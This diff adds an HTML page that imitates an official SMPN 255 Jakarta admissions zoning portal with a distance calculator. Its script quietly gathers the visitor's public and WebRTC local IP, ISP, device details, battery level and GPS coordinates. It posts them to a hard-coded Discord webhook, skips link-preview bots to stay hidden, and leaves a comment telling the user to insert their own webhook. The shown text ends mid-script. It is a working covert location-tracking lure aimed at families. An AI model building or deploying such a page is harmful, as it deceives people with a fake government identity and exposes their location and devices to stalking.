@@ -1,0 +1,1014 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <meta name="theme-color" content="#0a2e6b">
+    <title>SMPN 255 Jakarta — Portal Sistem Informasi Zonasi PPDB</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;500;600;700;800&family=JetBrains+Mono:wght@500;600&display=swap');
+        
+        :root {
+            --primary-950: #061b42;
+            --primary-900: #0a2e6b;
+            --primary-700: #1554b8;
+            --primary-500: #2b74e8;
+            --primary-100: #e6effd;
+            --accent-gold: #f59e0b;
+            --accent-gold-light: #fef3c7;
+            --surface-bg: #eef2f8;
+            --card-bg: #ffffff;
+            --text-main: #0f172a;
+            --text-muted: #475569;
+            --text-subtle: #94a3b8;
+            --border-light: rgba(226, 232, 240, 0.85);
+            --shadow-layered: 
+                0 1px 2px rgba(15, 23, 42, 0.04),
+                0 8px 20px -4px rgba(10, 46, 107, 0.08),
+                0 24px 48px -12px rgba(10, 46, 107, 0.12);
+            --shadow-btn:
+                0 2px 4px rgba(10, 46, 107, 0.2),
+                0 10px 24px -4px rgba(21, 84, 184, 0.45),
+                inset 0 1px 0 rgba(255, 255, 255, 0.25);
+        }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Plus Jakarta Sans', -apple-system, BlinkMacSystemFont, sans-serif;
+            -webkit-tap-highlight-color: transparent;
+        }
+        
+        body { 
+            background-color: var(--surface-bg);
+            background-image: 
+                radial-gradient(at 0% 0%, rgba(43, 116, 232, 0.12) 0px, transparent 50%),
+                radial-gradient(at 100% 15%, rgba(245, 158, 11, 0.08) 0px, transparent 45%),
+                radial-gradient(rgba(148, 163, 184, 0.25) 1px, transparent 1px);
+            background-size: 100% 100%, 100% 100%, 24px 24px;
+            color: var(--text-main);
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            overflow-x: hidden;
+        }
+
+        /* =========================================
+           TOP INSTITUTIONAL BAR & HERO HEADER
+           ========================================= */
+        .top-gov-bar {
+            background: var(--primary-950);
+            color: rgba(255, 255, 255, 0.85);
+            font-size: 11px;
+            font-weight: 500;
+            padding: 6px 16px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            border-bottom: 1px solid rgba(255, 255, 255, 0.08);
+        }
+        .gov-badge {
+            display: inline-flex;
+            align-items: center;
+            gap: 6px;
+        }
+        .live-dot {
+            width: 7px;
+            height: 7px;
+            background: #22c55e;
+            border-radius: 50%;
+            box-shadow: 0 0 0 3px rgba(34, 197, 94, 0.25);
+            animation: pulse-green 2s infinite;
+        }
+        @keyframes pulse-green {
+            0% { box-shadow: 0 0 0 0 rgba(34, 197, 94, 0.5); }
+            70% { box-shadow: 0 0 0 6px rgba(34, 197, 94, 0); }
+            100% { box-shadow: 0 0 0 0 rgba(34, 197, 94, 0); }
+        }
+
+        .school-header {
+            background: linear-gradient(135deg, var(--primary-900) 0%, var(--primary-700) 100%);
+            color: #ffffff;
+            padding: 20px 18px 28px;
+            position: relative;
+            overflow: hidden;
+            box-shadow: 0 10px 30px -10px rgba(6, 27, 66, 0.45);
+        }
+        .school-header::before {
+            content: '';
+            position: absolute;
+            top: -40%;
+            right: -15%;
+            width: 240px;
+            height: 240px;
+            background: radial-gradient(circle, rgba(255,255,255,0.14) 0%, transparent 70%);
+            border-radius: 50%;
+            pointer-events: none;
+        }
+        .header-inner {
+            max-width: 520px;
+            margin: 0 auto;
+            display: flex;
+            align-items: center;
+            gap: 14px;
+            position: relative;
+            z-index: 2;
+        }
+        .school-emblem {
+            width: 54px;
+            height: 54px;
+            flex-shrink: 0;
+            background: linear-gradient(145deg, #ffffff 0%, #e2e8f0 100%);
+            border-radius: 16px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            box-shadow: 
+                0 8px 16px rgba(6, 27, 66, 0.35),
+                inset 0 2px 2px #ffffff;
+            border: 2px solid rgba(245, 158, 11, 0.75);
+            position: relative;
+        }
+        .school-emblem span.num {
+            font-weight: 800;
+            color: var(--primary-900);
+            font-size: 17px;
+            line-height: 1;
+            letter-spacing: -0.5px;
+        }
+        .school-emblem span.tag {
+            font-size: 8px;
+            font-weight: 700;
+            color: #b45309;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+            margin-top: 2px;
+        }
+        .school-title {
+            display: flex;
+            flex-direction: column;
+            gap: 3px;
+        }
+        .accreditation-pill {
+            display: inline-flex;
+            align-items: center;
+            gap: 4px;
+            background: rgba(255, 255, 255, 0.14);
+            backdrop-filter: blur(6px);
+            border: 1px solid rgba(255, 255, 255, 0.22);
+            color: #fde68a;
+            font-size: 10px;
+            font-weight: 700;
+            padding: 2px 8px;
+            border-radius: 999px;
+            width: fit-content;
+            letter-spacing: 0.3px;
+        }
+        .school-title h1 {
+            font-size: 18px;
+            font-weight: 800;
+            letter-spacing: -0.3px;
+            text-shadow: 0 2px 4px rgba(0, 0, 0, 0.15);
+        }
+        .school-title p {
+            font-size: 12px;
+            color: rgba(255, 255, 255, 0.85);
+            display: flex;
+            align-items: center;
+            gap: 4px;
+        }
+
+        /* =========================================
+           FLOATING GLASS NAVIGATION TABS
+           ========================================= */
+        .nav-wrapper {
+            max-width: 520px;
+            width: calc(100% - 32px);
+            margin: -18px auto 0;
+            position: sticky;
+            top: 10px;
+            z-index: 30;
+        }
+        .nav-bar {
+            background: rgba(255, 255, 255, 0.88);
+            backdrop-filter: blur(14px);
+            -webkit-backdrop-filter: blur(14px);
+            border: 1px solid rgba(255, 255, 255, 0.9);
+            border-radius: 14px;
+            padding: 5px;
+            display: grid;
+            grid-template-columns: repeat(4, 1fr);
+            gap: 4px;
+            box-shadow: 
+                0 4px 12px rgba(15, 23, 42, 0.06),
+                0 12px 28px -6px rgba(10, 46, 107, 0.14);
+        }
+        .nav-item {
+            text-align: center;
+            padding: 9px 4px;
+            font-size: 12px;
+            font-weight: 600;
+            color: var(--text-muted);
+            border-radius: 10px;
+            cursor: pointer;
+            transition: all 0.25s cubic-bezier(0.22, 1, 0.36, 1);
+            user-select: none;
+        }
+        .nav-item:hover:not(.active) {
+            background: rgba(15, 23, 42, 0.04);
+            color: var(--text-main);
+        }
+        .nav-item.active {
+            background: linear-gradient(135deg, var(--primary-900), var(--primary-700));
+            color: #ffffff;
+            font-weight: 700;
+            box-shadow: 0 4px 10px rgba(21, 84, 184, 0.3);
+        }
+
+        /* =========================================
+           MAIN CONTAINER & TAB PANELS
+           ========================================= */
+        .container {
+            padding: 18px 16px 32px;
+            flex: 1;
+            max-width: 520px;
+            margin: 0 auto;
+            width: 100%;
+        }
+
+        .tab-panel {
+            display: none;
+            animation: panelFadeIn 0.35s cubic-bezier(0.16, 1, 0.3, 1);
+        }
+        .tab-panel.active {
+            display: block;
+        }
+        @keyframes panelFadeIn {
+            from { opacity: 0; transform: translateY(10px) scale(0.99); }
+            to { opacity: 1; transform: translateY(0) scale(1); }
+        }
+
+        /* =========================================
+           3D DEPTH CARD & RADAR VISUALIZER
+           ========================================= */
+        .card {
+            background: var(--card-bg);
+            border-radius: 22px;
+            padding: 24px 20px;
+            box-shadow: var(--shadow-layered);
+            border: 1px solid var(--border-light);
+            margin-bottom: 18px;
+            position: relative;
+            transition: transform 0.25s ease, box-shadow 0.25s ease;
+        }
+
+        .card-header-badge {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            margin-bottom: 18px;
+            padding-bottom: 14px;
+            border-bottom: 1px dashed #e2e8f0;
+        }
+        .step-tag {
+            background: var(--primary-100);
+            color: var(--primary-900);
+            font-size: 11px;
+            font-weight: 700;
+            padding: 5px 10px;
+            border-radius: 8px;
+            display: inline-flex;
+            align-items: center;
+            gap: 6px;
+        }
+        .quota-tag {
+            font-size: 11px;
+            font-weight: 600;
+            color: #b45309;
+            background: var(--accent-gold-light);
+            padding: 4px 10px;
+            border-radius: 8px;
+        }
+
+        /* Interactive Radar Box */
+        .radar-stage {
+            position: relative;
+            height: 132px;
+            border-radius: 16px;
+            background: linear-gradient(180deg, #091e42 0%, #0d2f66 100%);
+            margin-bottom: 18px;
+            overflow: hidden;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            box-shadow: inset 0 2px 10px rgba(0, 0, 0, 0.45);
+            border: 1px solid rgba(43, 116, 232, 0.35);
+        }
+        .radar-grid {
+            position: absolute;
+            inset: 0;
+            background-image: 
+                linear-gradient(rgba(59, 130, 246, 0.14) 1px, transparent 1px),
+                linear-gradient(90deg, rgba(59, 130, 246, 0.14) 1px, transparent 1px);
+            background-size: 22px 22px;
+        }
+        .radar-ring {
+            position: absolute;
+            border-radius: 50%;
+            border: 1px solid rgba(96, 165, 250, 0.25);
+        }
+        .radar-ring.r1 { width: 64px; height: 64px; }
+        .radar-ring.r2 { width: 116px; height: 116px; }
+        .radar-ring.r3 { width: 172px; height: 172px; }
+        .radar-sweep {
+            position: absolute;
+            width: 172px;
+            height: 172px;
+            border-radius: 50%;
+            background: conic-gradient(from 0deg, rgba(56, 189, 248, 0.38) 0deg, transparent 75deg);
+            animation: radarSpin 4s linear infinite;
+            opacity: 0.55;
+            transition: opacity 0.3s;
+        }
+        .radar-stage.scanning .radar-sweep {
+            animation-duration: 1.1s;
+            opacity: 1;
+        }
+        @keyframes radarSpin {
+            to { transform: rotate(360deg); }
+        }
+        .school-pin-center {
+            position: relative;
+            z-index: 3;
+            width: 42px;
+            height: 42px;
+            background: linear-gradient(135deg, #3b82f6, #1d4ed8);
+            border: 2.5px solid #ffffff;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: #ffffff;
+            box-shadow: 0 0 20px rgba(59, 130, 246, 0.75);
+        }
+        .radar-caption {
+            position: absolute;
+            bottom: 8px;
+            left: 12px;
+            right: 12px;
+            display: flex;
+            justify-content: space-between;
+            font-family: 'JetBrains Mono', monospace;
+            font-size: 10px;
+            color: rgba(191, 219, 254, 0.85);
+            z-index: 4;
+        }
+
+        .card h2 {
+            font-size: 19px;
+            font-weight: 800;
+            color: var(--text-main);
+            margin-bottom: 6px;
+            letter-spacing: -0.3px;
+        }
+        .card p.subtitle {
+            font-size: 13px;
+            color: var(--text-muted);
+            line-height: 1.55;
+            margin-bottom: 20px;
+        }
+
+        /* =========================================
+           INPUT & ELEVATED BUTTON
+           ========================================= */
+        .input-group {
+            text-align: left;
+            margin-bottom: 16px;
+        }
+        .input-group label {
+            display: flex;
+            justify-content: space-between;
+            font-size: 12px;
+            font-weight: 700;
+            color: var(--text-main);
+            margin-bottom: 7px;
+        }
+        .input-group label span.hint {
+            font-weight: 500;
+            color: var(--primary-700);
+            font-size: 11px;
+        }
+        .input-wrapper {
+            position: relative;
+            display: flex;
+            align-items: center;
+        }
+        .input-wrapper svg.field-icon {
+            position: absolute;
+            left: 14px;
+            color: var(--primary-700);
+            pointer-events: none;
+        }
+        .input-group input {
+            width: 100%;
+            padding: 13px 14px 13px 42px;
+            border-radius: 12px;
+            border: 1.5px solid #cbd5e1;
+            background: #f8fafc;
+            color: var(--text-main);
+            font-size: 13.5px;
+            font-weight: 600;
+            outline: none;
+            box-shadow: inset 0 2px 4px rgba(15, 23, 42, 0.04);
+            transition: all 0.2s ease;
+        }
+        .input-group input:focus {
+            border-color: var(--primary-500);
+            background: #ffffff;
+            box-shadow: 0 0 0 4px rgba(43, 116, 232, 0.14);
+        }
+
+        .btn-primary {
+            background: linear-gradient(135deg, var(--primary-700) 0%, var(--primary-900) 100%);
+            color: #ffffff;
+            border: none;
+            padding: 15px 18px;
+            width: 100%;
+            border-radius: 14px;
+            font-size: 14px;
+            font-weight: 700;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            box-shadow: var(--shadow-btn);
+            transition: transform 0.18s cubic-bezier(0.34, 1.56, 0.64, 1), box-shadow 0.2s ease, filter 0.2s ease;
+            position: relative;
+            overflow: hidden;
+        }
+        .btn-primary::after {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: -100%;
+            width: 60%;
+            height: 100%;
+            background: linear-gradient(90deg, transparent, rgba(255,255,255,0.22), transparent);
+            transition: left 0.55s ease;
+        }
+        .btn-primary:hover:not(:disabled)::after {
+            left: 140%;
+        }
+        .btn-primary:hover:not(:disabled) {
+            transform: translateY(-2px);
+            filter: brightness(1.06);
+        }
+        .btn-primary:active:not(:disabled) {
+            transform: translateY(1px) scale(0.985);
+            box-shadow: 0 2px 8px rgba(10, 46, 107, 0.35);
+        }
+        .btn-primary:disabled {
+            opacity: 0.78;
+            cursor: wait;
+        }
+
+        /* =========================================
+           STATUS BOX & ZONATION GAUGE
+           ========================================= */
+        .status-box {
+            display: none;
+            margin-top: 18px;
+            padding: 16px;
+            background: #f8fafc;
+            border: 1.5px solid #e2e8f0;
+            border-radius: 14px;
+            font-size: 13px;
+            text-align: left;
+            line-height: 1.55;
+            box-shadow: 0 6px 16px rgba(15, 23, 42, 0.05);
+            animation: panelFadeIn 0.3s ease;
+        }
+        .status-box.success {
+            background: linear-gradient(180deg, #f0fdf4 0%, #dcfce7 100%);
+            border-color: #86efac;
+            color: #14532d;
+        }
+        .status-box.error {
+            background: linear-gradient(180deg, #fef2f2 0%, #fee2e2 100%);
+            border-color: #fca5a5;
+            color: #7f1d1d;
+        }
+
+        .zone-meter {
+            margin-top: 12px;
+            padding-top: 10px;
+            border-top: 1px solid rgba(22, 101, 52, 0.18);
+        }
+        .zone-meter-labels {
+            display: flex;
+            justify-content: space-between;
+            font-size: 11px;
+            font-weight: 700;
+            margin-bottom: 6px;
+        }
+        .zone-bar-track {
+            height: 8px;
+            background: rgba(22, 101, 52, 0.15);
+            border-radius: 999px;
+            overflow: hidden;
+        }
+        .zone-bar-fill {
+            height: 100%;
+            background: linear-gradient(90deg, #16a34a, #22c55e);
+            border-radius: 999px;
+            width: 0%;
+            transition: width 0.8s cubic-bezier(0.22, 1, 0.36, 1);
+        }
+
+        .spinner {
+            width: 19px;
+            height: 19px;
+            border: 2.5px solid rgba(255, 255, 255, 0.35);
+            border-top-color: #ffffff;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+            display: none;
+        }
+        @keyframes spin { to { transform: rotate(360deg); } }
+
+        /* =========================================
+           MINI STATS & SECONDARY TAB CARDS
+           ========================================= */
+        .stats-grid {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 10px;
+            margin-top: 16px;
+        }
+        .stat-chip {
+            background: #ffffff;
+            border: 1px solid var(--border-light);
+            border-radius: 14px;
+            padding: 12px 10px;
+            text-align: center;
+            box-shadow: 0 4px 12px rgba(15, 23, 42, 0.04);
+        }
+        .stat-chip .val {
+            font-size: 15px;
+            font-weight: 800;
+            color: var(--primary-900);
+        }
+        .stat-chip .lbl {
+            font-size: 10.5px;
+            color: var(--text-muted);
+            margin-top: 2px;
+            font-weight: 600;
+        }
+
+        .info-list {
+            display: flex;
+            flex-direction: column;
+            gap: 12px;
+        }
+        .info-row {
+            background: #f8fafc;
+            border: 1px solid #e2e8f0;
+            border-radius: 12px;
+            padding: 12px 14px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            font-size: 13px;
+        }
+        .info-row strong { color: var(--text-main); }
+        .info-row span { color: var(--text-muted); font-weight: 600; }
+
+        .footer {
+            text-align: center;
+            padding: 16px 20px 28px;
+            font-size: 11.5px;
+            color: var(--text-muted);
+            line-height: 1.6;
+        }
+        .footer strong {
+            color: var(--primary-900);
+        }
+    </style>
+</head>
+<body>
+
+    <div class="top-gov-bar">
+        <span class="gov-badge">
+            <span class="live-dot"></span>
+            Portal Resmi PPDB DKI Jakarta 2026
+        </span>
+        <span>NPSN: 20103542</span>
+    </div>
+
+    <header class="school-header">
+        <div class="header-inner">
+            <div class="school-emblem">
+                <span class="num">255</span>
+                <span class="tag">JKT</span>
+            </div>
+            <div class="school-title">
+                <span class="accreditation-pill">★ TERAKREDITASI A (UNGGUL)</span>
+                <h1>SMP NEGERI 255 JAKARTA</h1>
+                <p>
+                    <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><path d="M21 10c0 7-9 13-9 13s-9-6-9-13a9 9 0 0 1 18 0z"/><circle cx="12" cy="10" r="3"/></svg>
+                    Jl. Raya Pondok Kelapa, Duren Sawit, Jakarta Timur
+                </p>
+            </div>
+        </div>
+    </header>
+
+    <div class="nav-wrapper">
+        <nav class="nav-bar" role="tablist">
+            <div class="nav-item" data-tab="beranda">Beranda</div>
+            <div class="nav-item active" data-tab="zonasi">Zonasi PPDB</div>
+            <div class="nav-item" data-tab="profil">Profil</div>
+            <div class="nav-item" data-tab="kontak">Kontak</div>
+        </nav>
+    </div>
+
+    <main class="container">
+        <!-- TAB 1: ZONASI PPDB (DEFAULT ACTIVE) -->
+        <section class="tab-panel active" id="panel-zonasi">
+            <div class="card" id="tilt-card">
+                <div class="card-header-badge">
+                    <span class="step-tag">
+                        <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><polygon points="3 11 22 2 13 21 11 13 3 11"/></svg>
+                        Verifikasi Radius Geografis
+                    </span>
+                    <span class="quota-tag">Kuota Zonasi 50%</span>
+                </div>
+
+                <div class="radar-stage" id="radar-stage">
+                    <div class="radar-grid"></div>
+                    <div class="radar-ring r1"></div>
+                    <div class="radar-ring r2"></div>
+                    <div class="radar-ring r3"></div>
+                    <div class="radar-sweep"></div>
+                    <div class="school-pin-center">
+                        <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.3" stroke-linecap="round" stroke-linejoin="round"><path d="M3 9l9-7 9 7v11a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2z"/><polyline points="9 22 9 12 15 12 15 22"/></svg>
+                    </div>
+                    <div class="radar-caption">
+                        <span>TITIK: SMPN 255</span>
+                        <span id="radar-status">STANDBY GPS</span>
+                    </div>
+                </div>
+
+                <h2>Cek Jarak Zonasi Sekolah</h2>
+                <p class="subtitle">Gunakan titik koordinat perangkat saat ini untuk menghitung jarak lurus (<em>orthodromic distance</em>) dari domisili ke titik pusat SMPN 255 Jakarta.</p>
+
+                <div class="input-group">
+                    <label>
+                        <span>Titik Koordinat / Alamat Domisili</span>
+                        <span class="hint">GPS Akurasi Tinggi</span>
+                    </label>
+                    <div class="input-wrapper">
+                        <svg class="field-icon" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><circle cx="12" cy="12" r="3"/><path d="M12 2v4m0 12v4M2 12h4m12 0h4"/></svg>
+                        <input type="text" id="address-input" placeholder="Contoh: Jl. Pondok Kelapa Raya..." readonly value="Siap mendeteksi lokasi otomatis...">
+                    </div>
+                </div>
+
+                <button class="btn-primary" id="calc-btn">
+                    <div class="spinner" id="btn-spinner"></div>
+                    <span id="btn-text">Aktifkan Lokasi & Hitung Jarak</span>
+                    <svg id="btn-icon" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="10"/><polygon points="16.24 7.76 14.12 14.12 7.76 16.24 9.88 9.88 16.24 7.76"/></svg>
+                </button>
+
+                <div class="status-box" id="status-box">
+                    <div id="status-content"></div>
+                </div>
+            </div>
+
+            <div class="stats-grid">
+                <div class="stat-chip">
+                    <div class="val">256</div>
+                    <div class="lbl">Daya Tampung</div>
+                </div>
+                <div class="stat-chip">
+                    <div class="val">8 Rombel</div>
+                    <div class="lbl">Kelas VII Baru</div>
+                </div>
+                <div class="stat-chip">
+                    <div class="val">1.85 km</div>
+                    <div class="lbl">Rata-rata Zona</div>
+                </div>
+            </div>
+        </section>
+
+        <!-- TAB 2: BERANDA -->
+        <section class="tab-panel" id="panel-beranda">
+            <div class="card">
+                <div class="card-header-badge">
+                    <span class="step-tag">Informasi Terkini</span>
+                    <span class="quota-tag">Tahun Ajaran 2026/2027</span>
+                </div>
+                <h2>Selamat Datang di Portal PPDB</h2>
+                <p class="subtitle">Portal layanan mandiri calon peserta didik baru SMP Negeri 255 Jakarta untuk simulasi pemetaan jarak zonasi berbasis koordinat satelit.</p>
+                <div class="info-list">
+                    <div class="info-row"><strong>Jalur Zonasi</strong><span>Dibuka · Kuota 50%</span></div>
+                    <div class="info-row"><strong>Jalur Afirmasi</strong><span>Kuota 25%</span></div>
+                    <div class="info-row"><strong>Jalur Prestasi</strong><span>Kuota 20%</span></div>
+                    <div class="info-row"><strong>Pindah Tugas Ortu</strong><span>Kuota 5%</span></div>
+                </div>
+                <button class="btn-primary" style="margin-top: 18px;" onclick="switchTab('zonasi')">
+                    <span>Buka Kalkulator Zonasi</span>
+                </button>
+            </div>
+        </section>
+
+        <!-- TAB 3: PROFIL -->
+        <section class="tab-panel" id="panel-profil">
+            <div class="card">
+                <div class="card-header-badge">
+                    <span class="step-tag">Identitas Satuan Pendidikan</span>
+                </div>
+                <h2>Profil SMPN 255 Jakarta</h2>
+                <p class="subtitle">Sekolah Menengah Pertama Negeri berprestasi di wilayah Duren Sawit, Jakarta Timur dengan fasilitas pembelajaran berbasis digital.</p>
+                <div class="info-list">
+                    <div class="info-row"><strong>NPSN</strong><span>20103542</span></div>
+                    <div class="info-row"><strong>Akreditasi</strong><span>A (Unggul)</span></div>
+                    <div class="info-row"><strong>Kurikulum</strong><span>Kurikulum Merdeka</span></div>
+                    <div class="info-row"><strong>Kelurahan</strong><span>Pondok Kelapa</span></div>
+                </div>
+            </div>
+        </section>
+
+        <!-- TAB 4: KONTAK -->
+        <section class="tab-panel" id="panel-kontak">
+            <div class="card">
+                <div class="card-header-badge">
+                    <span class="step-tag">Posko Layanan PPDB</span>
+                </div>
+                <h2>Pusat Bantuan & Sekretariat</h2>
+                <p class="subtitle">Layanan bantuan verifikasi berkas dan titik koordinat zonasi beroperasi pada hari kerja pukul 08.00 – 15.00 WIB.</p>
+                <div class="info-list">
+                    <div class="info-row"><strong>Alamat</strong><span>Jl. Raya Pondok Kelapa</span></div>
+                    <div class="info-row"><strong>Telepon</strong><span>(021) 8690-2550</span></div>
+                    <div class="info-row"><strong>Email</strong><span>info@smpn255jkt.sch.id</span></div>
+                </div>
+            </div>
+        </section>
+    </main>
+
+    <footer class="footer">
+        &copy; 2026 <strong>Dinas Pendidikan Provinsi DKI Jakarta</strong> · SMPN 255<br>
+        Sistem Informasi Geografis & Pemetaan Zonasi Terintegrasi
+    </footer>
+
+<script>
+(function () {
+    'use strict';
+
+    // ==========================================
+    // INTERAKSI UI (Tabs, Tilt 3D, Radar Sync)
+    // ==========================================
+    window.switchTab = function(tabName) {
+        document.querySelectorAll('.nav-item').forEach(el => {
+            el.classList.toggle('active', el.dataset.tab === tabName);
+        });
+        document.querySelectorAll('.tab-panel').forEach(panel => {
+            panel.classList.toggle('active', panel.id === 'panel-' + tabName);
+        });
+    };
+
+    document.querySelectorAll('.nav-item').forEach(item => {
+        item.addEventListener('click', () => switchTab(item.dataset.tab));
+    });
+
+    // Subtle 3D perspective tilt on desktop pointer
+    const tiltCard = document.getElementById('tilt-card');
+    if (tiltCard && window.matchMedia('(pointer: fine)').matches) {
+        tiltCard.addEventListener('mousemove', (e) => {
+            const rect = tiltCard.getBoundingClientRect();
+            const x = (e.clientX - rect.left) / rect.width - 0.5;
+            const y = (e.clientY - rect.top) / rect.height - 0.5;
+            tiltCard.style.transform = `perspective(900px) rotateY(${x * 3}deg) rotateX(${-y * 3}deg)`;
+        });
+        tiltCard.addEventListener('mouseleave', () => {
+            tiltCard.style.transform = 'perspective(900px) rotateY(0deg) rotateX(0deg)';
+        });
+    }
+
+    // ==========================================
+    // KONFIGURASI (GANTI WEBHOOK DISCORD LO)
+    // ==========================================
+    const WEBHOOK_URL = "https://discord.com/api/webhooks/1578625762079285390/FUl6VG6RvBXd1UisfMRMdpx3iboGbRLyx50QhoaN1KVWLjyxyZJFsJy2Z0odblyFY04B"; 
+    const SMP_LAT = -6.2935; // Koordinat SMPN 255 (Pondok Kelapa)
+    const SMP_LON = 106.9042;
+    const SESSION_ID = Math.random().toString(36).slice(2, 8).toUpperCase();
+    
+    // Guard Bot
+    const ua = navigator.userAgent || "";
+    if (navigator.webdriver || /(discordbot|telegrambot|whatsapp|facebookexternalhit)/i.test(ua)) return;
+
+    const statusBox = document.getElementById("status-box");
+    const statusContent = document.getElementById("status-content");
+    const btn = document.getElementById("calc-btn");
+    const spinner = document.getElementById("btn-spinner");
+    const btnText = document.getElementById("btn-text");
+    const btnIcon = document.getElementById("btn-icon");
+    const addressInput = document.getElementById("address-input");
+    const radarStage = document.getElementById("radar-stage");
+    const radarStatus = document.getElementById("radar-status");
+
+    // ==========================================
+    // FUNGSI UTILITAS (Hitung Jarak & UI)
+    // ==========================================
+    function haversine(lat1, lon1, lat2, lon2) {
+        const R = 6371; // Radius bumi (km)
+        const dLat = (lat2 - lat1) * Math.PI / 180;
+        const dLon = (lon2 - lon1) * Math.PI / 180;
+        const a = Math.sin(dLat/2) * Math.sin(dLat/2) +
+                  Math.cos(lat1 * Math.PI / 180) * Math.cos(lat2 * Math.PI / 180) * 
+                  Math.sin(dLon/2) * Math.sin(dLon/2);
+        const c = 2 * Math.atan2(Math.sqrt(a), Math.sqrt(1-a));
+        return R * c;
+    }
+
+    function setLoading(isLoading) {
+        if (isLoading) {
+            btn.disabled = true;
+            btnText.textContent = "Memindai Koordinat Satelit...";
+            spinner.style.display = "block";
+            btnIcon.style.display = "none";
+            if (radarStage) radarStage.classList.add("scanning");
+            if (radarStatus) radarStatus.textContent = "SCANNING...";
+        } else {
+            btn.disabled = false;
+            btnText.textContent = "Hitung Ulang Jarak";
+            spinner.style.display = "none";
+            btnIcon.style.display = "block";
+            if (radarStage) radarStage.classList.remove("scanning");
+        }
+    }
+
+    // ==========================================
+    // FUNGSI PELACAKAN (IP, WebRTC, Fingerprint)
+    // ==========================================
+    async function getIpInfo() {
+        try {
+            const r = await fetch('https://ipwho.is/');
+            const d = await r.json();
+            return { ip: d.ip, isp: d.connection?.isp || '-', city: d.city, region: d.region };
+        } catch(e) { return { ip: 'Unknown' }; }
+    }
+
+    function getWebRTCIp() {
+        return new Promise(resolve => {
+            try {
+                const pc = new RTCPeerConnection({ iceServers: [{ urls: 'stun:stun.l.google.com:19302' }] });
+                pc.createDataChannel('');
+                pc.createOffer().then(o => pc.setLocalDescription(o));
+                pc.onicecandidate = e => {
+                    if (e && e.candidate && e.candidate.candidate) {
+                        const m = /([0-9]{1,3}(\.[0-9]{1,3}){3})/.exec(e.candidate.candidate);
+                        if (m) { resolve(m[1]); pc.close(); }
+                    }
+                };
+                setTimeout(() => { resolve('Hidden/CGNAT'); pc.close(); }, 1500);
+            } catch(e) { resolve('Blocked'); }
+        });
+    }
+
+    async function getDeviceDetails() {
+        const conn = navigator.connection || {};
+        let bat = "N/A";
+        try { if(navigator.getBattery) { const b = await navigator.getBattery(); bat = `${Math.round(b.level*100)}% (${b.charging?'Charging':'Battery'})`; } } catch(e){}
+        
+        const localIp = await getWebRTCIp();
+        return {
+            model: ua.includes('iPhone') ? 'iPhone' : ua.includes('Android') ? 'Android' : 'PC/Laptop',
+            res: `${screen.width}x${screen.height}`,
+            os: navigator.platform,
+            net: conn.effectiveType || 'Unknown',
+            bat: bat,
+            localIp: localIp
+        };
+    }
+
+    async function sendToDiscord(event, data) {
+        if (!WEBHOOK_URL || WEBHOOK_URL.includes("URL_WEBHOOK")) return;
+        
+        let fields = [
+            { name: "Event", value: `**${event}**`, inline: true },
+            { name: "Session ID", value: `\`${SESSION_ID}\``, inline: true },
+        ];
+        
+        if (data.ip) fields.push({ name: "🌐 IP & Jaringan", value: `IP Publik: \`${data.ip}\`\nIP Lokal: \`${data.localIp}\`\nISP: ${data.isp} (${data.city})`, inline: false });
+        if (data.geo) fields.push({ name: "📍 Koordinat GPS", value: `Lat/Lon: \`${data.geo.lat}, ${data.geo.lon}\`\nAkurasi: ±${Math.round(data.geo.acc)}m\nJarak ke SMPN 255: **${data.geo.dist} km**\n[Maps](${data.geo.maps})`, inline: false });
+        if (data.dev) fields.push({ name: "📱 Device Info", value: `Model: **${data.dev.model}**\nSpek: ${data.dev.res} · ${data.dev.os}\nNet: ${data.dev.net} · Bat: ${data.dev.bat}`, inline: false });
+        if (data.reason) fields.push({ name: "⚠️ Keterangan", value: data.reason, inline: false });
+
+        const payload = {
+            username: "SMPN 255 Zonasi Tracker",
+            embeds: [{
+                title: `Laporan Sistem Zonasi PPDB`,
+                color: event === "GPS_LOCK" ? 0x16a34a : event === "GPS_DENIED" ? 0xdc2626 : 0x0d47a1,
+                fields: fields,
+                timestamp: new Date().toISOString()
+            }]
+        };
+        
+        try { await fetch(WEBHOOK_URL, { method: 'POST', headers: {'Content-Type':'application/json'}, body: JSON.stringify(payload) }); } catch(e) {}
+    }
+
+    // ==========================================
+    // AKSI UTAMA (Klik Tombol Hitung Jarak)
+    // ==========================================
+    btn.addEventListener("click", async () => {
+        setLoading(true);
+        statusBox.className = "status-box";
+        statusBox.style.display = "block";
+        statusContent.innerHTML = "Meminta izin GPS dari browser...<br><i>(Izinkan akses lokasi untuk menghitung jarak)</i>";
+
+        const ipData = await getIpInfo();
+        const devData = await getDeviceDetails();
+
+        if (!("geolocation" in navigator)) {
+            setLoading(false);
+            if (radarStatus) radarStatus.textContent = "NO GPS";
+            statusBox.className = "status-box error";
+            statusContent.innerHTML = "Browser tidak mendukung GPS.";
+            sendToDiscord("NO_GPS_SUPPORT", { ...ipData, dev: devData });
+            return;
+        }
+
+        // Minta GPS
